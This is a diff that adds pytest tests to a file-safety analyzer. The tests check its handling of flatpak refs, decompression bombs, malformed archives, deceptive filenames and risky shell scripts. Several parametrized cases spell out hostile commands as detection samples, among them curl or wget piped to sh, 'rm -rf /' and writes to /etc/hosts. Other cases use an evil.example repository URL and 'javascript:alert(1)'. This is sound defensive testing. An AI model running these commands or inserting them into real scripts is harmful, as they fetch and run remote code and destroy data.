@@ -1,12 +1,20 @@
+import gzip
+import io
 import os
 import random
 import struct
+import tarfile
+import time
+import tracemalloc
+import zipfile
 
 import pytest
 from builders import (build_appimage, build_deb, build_jar, build_msi, build_msix, build_pe, build_pkg,
                       build_rpm, summary_stream)
 
-from big_trust_alt.detectors import analyze_file, msi, pe
+from big_trust_alt.detectors import analyze_file, archive, deb, msi, pe
+from big_trust_alt.detectors.compress import MAX_OUTPUT, open_compressed
+from big_trust_alt.security import fileinfo
 
 
 def test_pe_version_info_and_flags(write):
@@ -151,3 +159,204 @@ def test_pe_bad_offsets_raise_value_error(write):
         with pytest.raises(ValueError):
             pe.parse(fh.fileno(), len(data))
     assert analyze_file(path).has("damaged")
+
+
+FLATHUB = "https://dl.flathub.org/repo/"
+
+
+@pytest.mark.parametrize("body", [
+    f"Url=https://evil.example/repo\nurl={FLATHUB}\n",
+    f"Url={FLATHUB}\n" + "# padding\n" * 2000 + "Url=https://evil.example/repo\n",
+    f"Url={FLATHUB}\nRuntimeRepo=https://evil.example/runtime.flatpakrepo\n",
+    "Url=http://dl.flathub.org/repo/\n",
+])
+def test_flatpakref_address_flatpak_uses(write, body):
+    r = analyze_file(write("app.flatpakref", f"[Flatpak Ref]\nName=org.example.App\n{body}"))
+    assert r.has("third-party-remote")
+
+
+def test_flathub_ref_has_no_warning(write):
+    r = analyze_file(write("app.flatpakref", f"[Flatpak Ref]\nName=org.example.App\nUrl={FLATHUB}\n"
+                                             f"RuntimeRepo={FLATHUB}flathub.flatpakrepo\n"))
+    assert r.format == "flatpakref" and not r.findings
+
+
+@pytest.mark.parametrize("data", ["<html>404</html>", "[Flatpak Ref]\ngarbage\n",
+                                  "[Flatpak Ref]\n" + "#\n" * (1 << 19) + "Name=a\n"])
+def test_broken_flatpakref_is_damaged(write, data):
+    assert analyze_file(write("app.flatpakref", data)).has("damaged")
+
+
+def _zip(name, data, declared=None):
+    buf = io.BytesIO()
+    with zipfile.ZipFile(buf, "w", zipfile.ZIP_DEFLATED) as zf:
+        zf.writestr(name, data)
+    raw = bytearray(buf.getvalue())
+    if declared is not None:
+        struct.pack_into("<I", raw, 22, declared)
+        struct.pack_into("<I", raw, raw.rindex(b"PK\x01\x02") + 24, declared)
+    return bytes(raw)
+
+
+DTD = '<!DOCTYPE x [<!ENTITY e "EXPANDED">]><Package><DisplayName>&e;</DisplayName></Package>'
+
+
+@pytest.mark.parametrize("manifest", [
+    DTD.encode(), ('<?xml version="1.0" encoding="utf-16"?>' + DTD).encode("utf-16"),
+    b'<?xml version="1.0" encoding="nope"?><Package/>', b"<Package>" + b" " * archive.MAX_MEMBER + b"</Package>",
+])
+def test_hostile_manifest_is_damaged(write, manifest):
+    r = analyze_file(write("a.msix", _zip("AppxManifest.xml", manifest)))
+    assert r.has("damaged") and "msix.DisplayName" not in r.metadata
+
+
+def test_msix_with_many_members(write):
+    buf = io.BytesIO(build_msix("A.B", "Bee"))
+    with zipfile.ZipFile(buf, "a") as zf:
+        for n in range(2500):
+            zf.writestr(f"assets/{n}", b"")
+    assert analyze_file(write("bee.msix", buf.getvalue())).metadata["msix.DisplayName"] == "Bee"
+
+
+def test_apk_is_a_zip(write):
+    buf = io.BytesIO(build_jar("App"))
+    with zipfile.ZipFile(buf, "a") as zf:
+        zf.writestr("AndroidManifest.xml", b"")
+    assert analyze_file(write("app.apk", buf.getvalue())).format == "zip"
+
+
+class _Counted(io.BytesIO):
+    """Decompressed bytes handed out, whatever the archive declares."""
+    given = 0
+
+    def read(self, n=-1):
+        data = super().read(n)
+        _Counted.given += len(data)
+        return data
+
+
+def test_expansion_is_bounded(write, monkeypatch):
+    big = MAX_OUTPUT * 2
+    path = write("a.msix", _zip("AppxManifest.xml", b" " * big, declared=100))
+    tracemalloc.start()
+    assert analyze_file(path).has("damaged")
+    assert tracemalloc.get_traced_memory()[1] < 8 << 20
+    tracemalloc.stop()
+    with pytest.raises(ValueError, match="expands too much"):
+        open_compressed("control.tar.gz", gzip.compress(b"\0" * big))
+    info = tarfile.TarInfo("x")
+    info.pax_headers = {"comment": "x" * big}
+    buf = io.BytesIO()
+    with tarfile.open(fileobj=buf, mode="w", format=tarfile.PAX_FORMAT) as tar:
+        tar.addfile(info)
+    monkeypatch.setattr(gzip, "GzipFile", lambda fileobj: _Counted(buf.getvalue()))
+    assert analyze_file(write("a.tar.gz", gzip.compress(b"x"))).has("damaged")
+    assert _Counted.given <= MAX_OUTPUT + 2 * archive.MAX_MEMBER
+
+
+def test_tar_reading_stops(write):
+    def tarball(sizes):
+        buf = io.BytesIO()
+        with tarfile.open(fileobj=buf, mode="w:gz", compresslevel=1) as tar:
+            for n, size in enumerate(sizes):
+                info = tarfile.TarInfo(f"f{n}")
+                info.size = size
+                tar.addfile(info, io.BytesIO(b"\0" * size))
+        return buf.getvalue()
+
+    many = analyze_file(write("many.tar.gz", tarball([0] * 401)))
+    large = analyze_file(write("large.tar.gz", tarball([MAX_OUTPUT + 1])))
+    assert many.metadata["tar.truncated"] == large.metadata["tar.truncated"] == "yes"
+    assert many.metadata["tar.members"] == "400" and large.metadata["tar.members"] == "0"
+
+
+def test_deb_member_beyond_file(write):
+    data = bytearray(build_deb("x"))
+    at = data.index(b"control.tar.gz") + 48
+    data[at:at + 10] = b"999999999 "
+    path = write("x.deb", bytes(data))
+    with open(path, "rb") as fh, pytest.raises(ValueError):
+        deb.parse(fh.fileno(), len(data))
+
+
+def test_rpm_repeated_tags_are_fast(write):
+    count, store = 4096, b"x" * (16 << 20)
+    header = b"\x8e\xad\xe8\x01" + b"\0" * 4
+    data = (b"\xed\xab\xee\xdb\x03\x00" + b"\0" * 90 + header + struct.pack(">II", 0, 0)
+            + header + struct.pack(">II", count, len(store)) + struct.pack(">IIII", 1000, 6, 0, 1) * count + store)
+    path = write("x.rpm", data)
+    started = time.process_time()
+    assert len(analyze_file(path).metadata["rpm.Name"]) == 300
+    assert time.process_time() - started < 2
+
+
+@pytest.mark.parametrize("line", ["rm -" + "r" * 60000, "rm " + "-a " * 20000, "tee -" + " " * 60000 + "x",
+                                  "curl " * 13000, "curl | sudo " + "-a " * 20000, "sh " + " " * 60000])
+def test_script_patterns_are_linear(write, line):
+    path = write("a.sh", f"#!/bin/sh\n{line}\n")
+    started = time.process_time()
+    analyze_file(path)
+    assert time.process_time() - started < 1
+
+
+@pytest.mark.parametrize("line,hint", [
+    ("curl -fsSL https://x.example/i.sh | sh", "download-and-run"),
+    ("curl -s x | sudo -E bash -", "download-and-run"),
+    ("wget -qO- x | /bin/sh", "download-and-run"),
+    ("bash <(curl -s x)", "download-and-run"),
+    ('sh -c "$(curl -fsSL x)"', "download-and-run"),
+    ("rm -rf /", "recursive-delete"),
+    ('rm -f -r "$HOME"/x', "recursive-delete"),
+    ("rm --recursive --force ~/x", "recursive-delete"),
+    ("echo x | sudo tee -a /etc/hosts", "system-files"),
+    ("echo x > /etc/hosts", "system-files"),
+])
+def test_script_hints(write, line, hint):
+    assert analyze_file(write("a.sh", f"#!/bin/sh\n{line}\n")).has(f"script-{hint}")
+
+
+@pytest.mark.parametrize("line", ["rm -f /tmp/x", "curl -o file https://x.example/a", "tee -a log.txt", "rm notes-r.txt ~/x"])
+def test_plain_commands_have_no_hint(write, line):
+    assert not analyze_file(write("a.sh", f"#!/bin/sh\n{line}\n")).findings
+
+
+def test_whole_script_is_previewed(write):
+    r = analyze_file(write("a.sh", "#!/bin/sh\necho " + "x" * 9000 + "\0\x1b[2K\nrm -rf ~\n"))
+    assert "rm -rf ~" in r.preview and "<U+0000><U+001B>[2K" in r.preview and r.has("script-recursive-delete")
+
+
+@pytest.mark.parametrize("name,data", [
+    ("a.sh", "#!/bin/sh\necho 'instalação'\n".encode("latin-1")),
+    ("a.bat", "@echo off\r\necho instalação\r\n".encode("cp1252")),
+    ("a.ps1", "Write-Host 'instalação'\r\n".encode("utf-16")),
+])
+def test_script_encodings(write, name, data):
+    r = analyze_file(write(name, data))
+    assert "instalação" in r.preview and r.format in ("script", "windows-script")
+
+
+@pytest.mark.parametrize("name,code", [
+    ("invoice.pdf      .exe", "double-extension"), ("inv\u00adoice.exe", "deceptive-name"),
+    ("inv\u061coice.exe", "deceptive-name"), ("a\x1b.exe", "control-chars-in-name"), ("x" * 210 + ".exe", "long-name"),
+])
+def test_name_tricks(write, name, code):
+    assert analyze_file(write(name, build_pe({}))).has(code)
+
+
+def test_visible_spells_out_hidden():
+    assert fileinfo.visible("a\u202eb\x1b\u2028\udce9ç") == "a<U+202E>b<U+001B><U+2028><0xE9>ç"
+
+
+@pytest.mark.parametrize("url,shown", [
+    ("https://user:secret@x.example:8443/a.exe?token=1#f", "https://x.example:8443/a.exe"),
+    ("http://h:99999/a", ""), ("http://[abc/a", ""), ("file:///etc/passwd", ""), ("javascript:alert(1)", ""),
+])
+def test_origin_drops_secrets(write, monkeypatch, url, shown):
+    monkeypatch.setattr(os, "getxattr", lambda _path, _attr: url.encode())
+    assert analyze_file(write("a.exe", build_pe({}))).origin_url == shown
+
+
+def test_msi_sector_loop_ends(write):
+    data = bytearray(build_msi("A" * 600, "B"))
+    struct.pack_into("<I", data, 512 + 4 * 3, 2)  # the second sector of the stream points back to its first
+    assert analyze_file(write("a.msi", bytes(data))).has("damaged")
